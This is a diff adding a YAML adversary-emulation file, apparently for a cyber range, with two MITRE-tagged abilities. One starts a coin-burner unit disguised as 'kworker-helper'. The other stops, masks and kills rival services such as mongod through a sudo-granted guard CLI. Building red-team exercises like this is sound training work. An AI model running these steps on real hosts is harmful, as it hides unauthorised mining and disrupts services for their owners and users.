@@ -1,0 +1,41 @@
+---
+- id: 6f2a1c9e-4b7d-4e83-9a5f-0c1d2e3f4a5b
+  name: Start the AnvilCoin burner
+  description: Starts the kworker-helper systemd unit on this host
+  tactic: execution
+  technique:
+    attack_id: T1059
+    name: "Command and Scripting Interpreter"
+  platforms:
+    linux:
+      sh:
+        command: |
+          if test -f /usr/local/lib/kworker-helper/.installed; then
+            sudo /usr/bin/systemctl start kworker-helper.service
+          fi
+  timeout: 60
+- id: dc2fd335-46f3-4ecc-be26-dd2f791038d4
+  name: Rival Cleanup
+  description: Stops rival services via the guard CLI (rangeweb on web, mongod on mongo)
+  tactic: impact
+  technique:
+    attack_id: T1485
+    name: "Data Destruction"
+  platforms:
+    linux:
+      sh:
+        command: |
+          # The box manifest is the single source of truth for the rival
+          # unit and kill-proc pattern (it carries the detected mongo unit
+          # name); the sudoers door grants exactly these guard-CLI lines
+          MANIFEST=/etc/range-implants/manifest.d/tier-2.conf
+          RIVAL_UNIT=$(awk '$1=="stop-unit" {print $2; exit}' "$MANIFEST" 2>/dev/null)
+          RIVAL_PATTERN=$(awk '$1=="kill-proc" {print $2; exit}' "$MANIFEST" 2>/dev/null)
+          if test -f /usr/local/lib/kworker-helper/.installed && [ -n "$RIVAL_UNIT" ]; then
+            sudo /usr/bin/python3 /usr/local/lib/range-implants/guard.py disrupt stop-unit "$RIVAL_UNIT"
+            sudo /usr/bin/python3 /usr/local/lib/range-implants/guard.py disrupt mask-unit "$RIVAL_UNIT"
+            if [ -n "$RIVAL_PATTERN" ]; then
+              sudo /usr/bin/python3 /usr/local/lib/range-implants/guard.py disrupt kill-proc "$RIVAL_PATTERN"
+            fi
+          fi
+  timeout: 60
